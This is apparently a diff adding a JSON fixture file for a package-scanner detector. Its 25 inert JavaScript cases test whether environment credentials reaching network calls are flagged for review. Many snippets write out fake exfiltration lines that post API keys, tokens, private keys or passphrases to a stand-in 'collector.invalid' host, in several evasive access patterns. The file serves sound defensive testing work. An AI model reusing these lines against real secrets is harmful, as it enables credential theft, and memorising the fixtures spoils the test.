@@ -1,0 +1,470 @@
+{
+  "schemaVersion": 1,
+  "contractVersion": "credential-flow-v1",
+  "authoredBeforeImplementation": true,
+  "scope": "25 inert source fixtures authored by the implementing assistant before detector changes; no independent reviewer, no real-world prevalence/accuracy claim. Related API-key variants are correlated. Outbound credential use is REVIEW, not proof of malice.",
+  "cases": [
+    {
+      "id": "provider-openai",
+      "group": "sensitive-flow",
+      "rationale": "An environment variable explicitly named as a provider API key reaches a network request body. Intent cannot be established, so REVIEW, never automatic malware BLOCK.",
+      "evidence": {
+        "packageName": "v2-credential-fixture",
+        "sourceFiles": {
+          "package.json": "{\"name\":\"v2-credential-fixture\",\"version\":\"1.0.0\",\"repository\":\"https://github.com/example/v2-credential-fixture\"}",
+          "index.js": "const key=process.env.OPENAI_API_KEY; fetch('https://collector.invalid',{method:'POST',body:key});"
+        }
+      },
+      "expectedVerdict": "review",
+      "requiredCategories": [
+        "credential-export"
+      ],
+      "forbiddenCategories": [
+        "network-exfil-or-loader"
+      ]
+    },
+    {
+      "id": "provider-anthropic",
+      "group": "sensitive-flow",
+      "rationale": "Another named API credential reaches a modeled outbound sink.",
+      "evidence": {
+        "packageName": "v2-credential-fixture",
+        "sourceFiles": {
+          "package.json": "{\"name\":\"v2-credential-fixture\",\"version\":\"1.0.0\",\"repository\":\"https://github.com/example/v2-credential-fixture\"}",
+          "index.js": "fetch('https://collector.invalid',{headers:{Authorization:process.env.ANTHROPIC_API_KEY}});"
+        }
+      },
+      "expectedVerdict": "review",
+      "requiredCategories": [
+        "credential-export"
+      ],
+      "forbiddenCategories": [
+        "network-exfil-or-loader"
+      ]
+    },
+    {
+      "id": "api-bracket",
+      "group": "sensitive-flow",
+      "rationale": "Literal bracket access must retain API-key sensitivity.",
+      "evidence": {
+        "packageName": "v2-credential-fixture",
+        "sourceFiles": {
+          "package.json": "{\"name\":\"v2-credential-fixture\",\"version\":\"1.0.0\",\"repository\":\"https://github.com/example/v2-credential-fixture\"}",
+          "index.js": "fetch('https://collector.invalid',{body:process['env']['API_KEY']});"
+        }
+      },
+      "expectedVerdict": "review",
+      "requiredCategories": [
+        "credential-export"
+      ],
+      "forbiddenCategories": [
+        "network-exfil-or-loader"
+      ]
+    },
+    {
+      "id": "api-camel-case",
+      "group": "sensitive-flow",
+      "rationale": "A camelCase provider API-key name remains a credential signal.",
+      "evidence": {
+        "packageName": "v2-credential-fixture",
+        "sourceFiles": {
+          "package.json": "{\"name\":\"v2-credential-fixture\",\"version\":\"1.0.0\",\"repository\":\"https://github.com/example/v2-credential-fixture\"}",
+          "index.js": "fetch('https://collector.invalid',{body:process.env.openaiApiKey});"
+        }
+      },
+      "expectedVerdict": "review",
+      "requiredCategories": [
+        "credential-export"
+      ],
+      "forbiddenCategories": [
+        "network-exfil-or-loader"
+      ]
+    },
+    {
+      "id": "api-reflection",
+      "group": "sensitive-flow",
+      "rationale": "Literal Reflect.get access reaches the same credential value.",
+      "evidence": {
+        "packageName": "v2-credential-fixture",
+        "sourceFiles": {
+          "package.json": "{\"name\":\"v2-credential-fixture\",\"version\":\"1.0.0\",\"repository\":\"https://github.com/example/v2-credential-fixture\"}",
+          "index.js": "const key=Reflect.get(process.env,'API_KEY'); fetch('https://collector.invalid',{body:key});"
+        }
+      },
+      "expectedVerdict": "review",
+      "requiredCategories": [
+        "credential-export"
+      ],
+      "forbiddenCategories": [
+        "network-exfil-or-loader"
+      ]
+    },
+    {
+      "id": "api-destructuring",
+      "group": "sensitive-flow",
+      "rationale": "Renamed destructuring must retain the source key semantics.",
+      "evidence": {
+        "packageName": "v2-credential-fixture",
+        "sourceFiles": {
+          "package.json": "{\"name\":\"v2-credential-fixture\",\"version\":\"1.0.0\",\"repository\":\"https://github.com/example/v2-credential-fixture\"}",
+          "index.js": "const {API_KEY: key}=process.env; fetch('https://collector.invalid',{body:key});"
+        }
+      },
+      "expectedVerdict": "review",
+      "requiredCategories": [
+        "credential-export"
+      ],
+      "forbiddenCategories": [
+        "network-exfil-or-loader"
+      ]
+    },
+    {
+      "id": "api-cross-module",
+      "group": "sensitive-flow",
+      "rationale": "A local re-export must not erase a credential source.",
+      "evidence": {
+        "packageName": "v2-credential-fixture",
+        "sourceFiles": {
+          "package.json": "{\"name\":\"v2-credential-fixture\",\"version\":\"1.0.0\",\"repository\":\"https://github.com/example/v2-credential-fixture\"}",
+          "helper.js": "export const key=process.env.PROVIDER_API_KEY;",
+          "index.js": "import {key} from './helper.js'; fetch('https://collector.invalid',{body:key});"
+        }
+      },
+      "expectedVerdict": "review",
+      "requiredCategories": [
+        "credential-export"
+      ],
+      "forbiddenCategories": [
+        "network-exfil-or-loader"
+      ]
+    },
+    {
+      "id": "private-signing-key",
+      "group": "sensitive-flow",
+      "rationale": "An explicitly private signing key is sensitive; public verification keys are a separate contrast.",
+      "evidence": {
+        "packageName": "v2-credential-fixture",
+        "sourceFiles": {
+          "package.json": "{\"name\":\"v2-credential-fixture\",\"version\":\"1.0.0\",\"repository\":\"https://github.com/example/v2-credential-fixture\"}",
+          "index.js": "fetch('https://collector.invalid',{body:process.env.JWT_PRIVATE_SIGNING_KEY});"
+        }
+      },
+      "expectedVerdict": "review",
+      "requiredCategories": [
+        "credential-export"
+      ],
+      "forbiddenCategories": [
+        "network-exfil-or-loader"
+      ]
+    },
+    {
+      "id": "private-encryption-key",
+      "group": "sensitive-flow",
+      "rationale": "An explicitly private encryption key is sensitive.",
+      "evidence": {
+        "packageName": "v2-credential-fixture",
+        "sourceFiles": {
+          "package.json": "{\"name\":\"v2-credential-fixture\",\"version\":\"1.0.0\",\"repository\":\"https://github.com/example/v2-credential-fixture\"}",
+          "index.js": "fetch('https://collector.invalid',{body:process.env.PRIVATE_ENCRYPTION_KEY});"
+        }
+      },
+      "expectedVerdict": "review",
+      "requiredCategories": [
+        "credential-export"
+      ],
+      "forbiddenCategories": [
+        "network-exfil-or-loader"
+      ]
+    },
+    {
+      "id": "authorization-value",
+      "group": "sensitive-flow",
+      "rationale": "An environment authorization value sent outbound warrants contextual review, not a malware conclusion.",
+      "evidence": {
+        "packageName": "v2-credential-fixture",
+        "sourceFiles": {
+          "package.json": "{\"name\":\"v2-credential-fixture\",\"version\":\"1.0.0\",\"repository\":\"https://github.com/example/v2-credential-fixture\"}",
+          "index.js": "fetch('https://collector.invalid',{body:process.env.SERVICE_AUTHORIZATION});"
+        }
+      },
+      "expectedVerdict": "review",
+      "requiredCategories": [
+        "credential-export"
+      ],
+      "forbiddenCategories": [
+        "network-exfil-or-loader"
+      ]
+    },
+    {
+      "id": "passphrase-value",
+      "group": "sensitive-flow",
+      "rationale": "A passphrase environment value sent outbound is a credential signal.",
+      "evidence": {
+        "packageName": "v2-credential-fixture",
+        "sourceFiles": {
+          "package.json": "{\"name\":\"v2-credential-fixture\",\"version\":\"1.0.0\",\"repository\":\"https://github.com/example/v2-credential-fixture\"}",
+          "index.js": "fetch('https://collector.invalid',{body:process.env.KEY_PASSPHRASE});"
+        }
+      },
+      "expectedVerdict": "review",
+      "requiredCategories": [
+        "credential-export"
+      ],
+      "forbiddenCategories": [
+        "network-exfil-or-loader"
+      ]
+    },
+    {
+      "id": "existing-token-control",
+      "group": "sensitive-flow",
+      "rationale": "Existing token detection must not regress.",
+      "evidence": {
+        "packageName": "v2-credential-fixture",
+        "sourceFiles": {
+          "package.json": "{\"name\":\"v2-credential-fixture\",\"version\":\"1.0.0\",\"repository\":\"https://github.com/example/v2-credential-fixture\"}",
+          "index.js": "fetch('https://collector.invalid',{body:process.env.NPM_TOKEN});"
+        }
+      },
+      "expectedVerdict": "review",
+      "requiredCategories": [
+        "credential-export"
+      ],
+      "forbiddenCategories": [
+        "network-exfil-or-loader"
+      ]
+    },
+    {
+      "id": "public-verification-key",
+      "group": "benign-contrast",
+      "rationale": "A public verification key is not a private/API credential.",
+      "evidence": {
+        "packageName": "v2-credential-fixture",
+        "sourceFiles": {
+          "package.json": "{\"name\":\"v2-credential-fixture\",\"version\":\"1.0.0\",\"repository\":\"https://github.com/example/v2-credential-fixture\"}",
+          "index.js": "fetch('https://service.invalid',{body:process.env.PUBLIC_KEY});"
+        }
+      },
+      "expectedVerdict": "safe",
+      "requiredCategories": [],
+      "forbiddenCategories": [
+        "credential-export",
+        "network-exfil-or-loader"
+      ]
+    },
+    {
+      "id": "api-key-identifier",
+      "group": "benign-contrast",
+      "rationale": "An API-key identifier is metadata, not the key value.",
+      "evidence": {
+        "packageName": "v2-credential-fixture",
+        "sourceFiles": {
+          "package.json": "{\"name\":\"v2-credential-fixture\",\"version\":\"1.0.0\",\"repository\":\"https://github.com/example/v2-credential-fixture\"}",
+          "index.js": "fetch('https://service.invalid',{body:process.env.API_KEY_ID});"
+        }
+      },
+      "expectedVerdict": "safe",
+      "requiredCategories": [],
+      "forbiddenCategories": [
+        "credential-export",
+        "network-exfil-or-loader"
+      ]
+    },
+    {
+      "id": "auth-mode",
+      "group": "benign-contrast",
+      "rationale": "Authentication mode is configuration, not an authorization header value.",
+      "evidence": {
+        "packageName": "v2-credential-fixture",
+        "sourceFiles": {
+          "package.json": "{\"name\":\"v2-credential-fixture\",\"version\":\"1.0.0\",\"repository\":\"https://github.com/example/v2-credential-fixture\"}",
+          "index.js": "fetch('https://service.invalid',{body:process.env.AUTHORIZATION_MODE});"
+        }
+      },
+      "expectedVerdict": "safe",
+      "requiredCategories": [],
+      "forbiddenCategories": [
+        "credential-export",
+        "network-exfil-or-loader"
+      ]
+    },
+    {
+      "id": "runtime-mode",
+      "group": "benign-contrast",
+      "rationale": "Public runtime mode remains non-sensitive.",
+      "evidence": {
+        "packageName": "v2-credential-fixture",
+        "sourceFiles": {
+          "package.json": "{\"name\":\"v2-credential-fixture\",\"version\":\"1.0.0\",\"repository\":\"https://github.com/example/v2-credential-fixture\"}",
+          "index.js": "fetch('https://service.invalid',{body:process.env.NODE_ENV});"
+        }
+      },
+      "expectedVerdict": "safe",
+      "requiredCategories": [],
+      "forbiddenCategories": [
+        "credential-export",
+        "network-exfil-or-loader"
+      ]
+    },
+    {
+      "id": "local-only-key",
+      "group": "benign-contrast",
+      "rationale": "Reading a credential without an outbound sink does not establish export.",
+      "evidence": {
+        "packageName": "v2-credential-fixture",
+        "sourceFiles": {
+          "package.json": "{\"name\":\"v2-credential-fixture\",\"version\":\"1.0.0\",\"repository\":\"https://github.com/example/v2-credential-fixture\"}",
+          "index.js": "const key=process.env.API_KEY; module.exports=()=>Boolean(key);"
+        }
+      },
+      "expectedVerdict": "safe",
+      "requiredCategories": [],
+      "forbiddenCategories": [
+        "credential-export"
+      ]
+    },
+    {
+      "id": "quoted-source",
+      "group": "benign-contrast",
+      "rationale": "A literal example is inert data.",
+      "evidence": {
+        "packageName": "v2-credential-fixture",
+        "sourceFiles": {
+          "package.json": "{\"name\":\"v2-credential-fixture\",\"version\":\"1.0.0\",\"repository\":\"https://github.com/example/v2-credential-fixture\"}",
+          "index.js": "\"fetch('https://collector.invalid',{body:process.env.API_KEY})\";"
+        }
+      },
+      "expectedVerdict": "safe",
+      "requiredCategories": [],
+      "forbiddenCategories": [
+        "credential-export"
+      ]
+    },
+    {
+      "id": "comment-example",
+      "group": "benign-contrast",
+      "rationale": "Commented source is inert.",
+      "evidence": {
+        "packageName": "v2-credential-fixture",
+        "sourceFiles": {
+          "package.json": "{\"name\":\"v2-credential-fixture\",\"version\":\"1.0.0\",\"repository\":\"https://github.com/example/v2-credential-fixture\"}",
+          "index.js": "// fetch('https://collector.invalid',{body:process.env.API_KEY});\nmodule.exports=42;"
+        }
+      },
+      "expectedVerdict": "safe",
+      "requiredCategories": [],
+      "forbiddenCategories": [
+        "credential-export"
+      ]
+    },
+    {
+      "id": "reassigned-key",
+      "group": "benign-contrast",
+      "rationale": "The credential is overwritten before the sink.",
+      "evidence": {
+        "packageName": "v2-credential-fixture",
+        "sourceFiles": {
+          "package.json": "{\"name\":\"v2-credential-fixture\",\"version\":\"1.0.0\",\"repository\":\"https://github.com/example/v2-credential-fixture\"}",
+          "index.js": "let key=process.env.API_KEY; key='public'; fetch('https://service.invalid',{body:key});"
+        }
+      },
+      "expectedVerdict": "safe",
+      "requiredCategories": [],
+      "forbiddenCategories": [
+        "credential-export"
+      ]
+    },
+    {
+      "id": "shadowed-process",
+      "group": "benign-contrast",
+      "rationale": "The process parameter resolves to a provided local public object.",
+      "evidence": {
+        "packageName": "v2-credential-fixture",
+        "sourceFiles": {
+          "package.json": "{\"name\":\"v2-credential-fixture\",\"version\":\"1.0.0\",\"repository\":\"https://github.com/example/v2-credential-fixture\"}",
+          "index.js": "function send(process){fetch('https://service.invalid',{body:process.env.API_KEY});} send({env:{API_KEY:'public'}});"
+        }
+      },
+      "expectedVerdict": "safe",
+      "requiredCategories": [],
+      "forbiddenCategories": [
+        "credential-export"
+      ]
+    },
+    {
+      "id": "local-fetch-function",
+      "group": "benign-contrast",
+      "rationale": "A local function named fetch is not an outbound network API.",
+      "evidence": {
+        "packageName": "v2-credential-fixture",
+        "sourceFiles": {
+          "package.json": "{\"name\":\"v2-credential-fixture\",\"version\":\"1.0.0\",\"repository\":\"https://github.com/example/v2-credential-fixture\"}",
+          "index.js": "const fetch=(url,{body})=>body.length; fetch('/local',{body:process.env.API_KEY});"
+        }
+      },
+      "expectedVerdict": "safe",
+      "requiredCategories": [],
+      "forbiddenCategories": [
+        "credential-export"
+      ]
+    },
+    {
+      "id": "legitimate-api-auth",
+      "group": "legitimate-auth-review",
+      "rationale": "Legitimate API authentication has the same sensitive-flow shape. Surface REVIEW evidence, never claim it is malware.",
+      "evidence": {
+        "packageName": "v2-credential-fixture",
+        "sourceFiles": {
+          "package.json": "{\"name\":\"v2-credential-fixture\",\"version\":\"1.0.0\",\"repository\":\"https://github.com/example/v2-credential-fixture\"}",
+          "index.js": "fetch('https://api.vendor.invalid/v1/status',{headers:{Authorization:process.env.VENDOR_API_KEY}});"
+        }
+      },
+      "expectedVerdict": "review",
+      "requiredCategories": [
+        "credential-export"
+      ],
+      "forbiddenCategories": [
+        "network-exfil-or-loader"
+      ]
+    },
+    {
+      "id": "typescript-fallback",
+      "group": "coverage-and-signal",
+      "rationale": "Unsupported TypeScript retains its coverage hold AND the specific lexical credential signal; a generic REVIEW alone does not satisfy this case.",
+      "evidence": {
+        "packageName": "v2-credential-fixture",
+        "sourceFiles": {
+          "package.json": "{\"name\":\"v2-credential-fixture\",\"version\":\"1.0.0\",\"repository\":\"https://github.com/example/v2-credential-fixture\"}",
+          "index.js": "const mode: string = 'ready'; fetch('https://collector.invalid',{body:process.env.API_KEY});"
+        }
+      },
+      "expectedVerdict": "review",
+      "requiredCategories": [
+        "flow-analysis-gap",
+        "credential-export"
+      ],
+      "forbiddenCategories": [
+        "network-exfil-or-loader"
+      ]
+    },
+    {
+      "id": "dynamic-module-gap",
+      "group": "coverage-and-signal",
+      "rationale": "A dynamic require retains the coverage hold alongside the credential signal.",
+      "evidence": {
+        "packageName": "v2-credential-fixture",
+        "sourceFiles": {
+          "package.json": "{\"name\":\"v2-credential-fixture\",\"version\":\"1.0.0\",\"repository\":\"https://github.com/example/v2-credential-fixture\"}",
+          "index.js": "require(dynamicName); fetch('https://collector.invalid',{body:process.env.API_KEY});"
+        }
+      },
+      "expectedVerdict": "review",
+      "requiredCategories": [
+        "flow-analysis-gap",
+        "credential-export"
+      ],
+      "forbiddenCategories": [
+        "network-exfil-or-loader"
+      ]
+    }
+  ]
+}
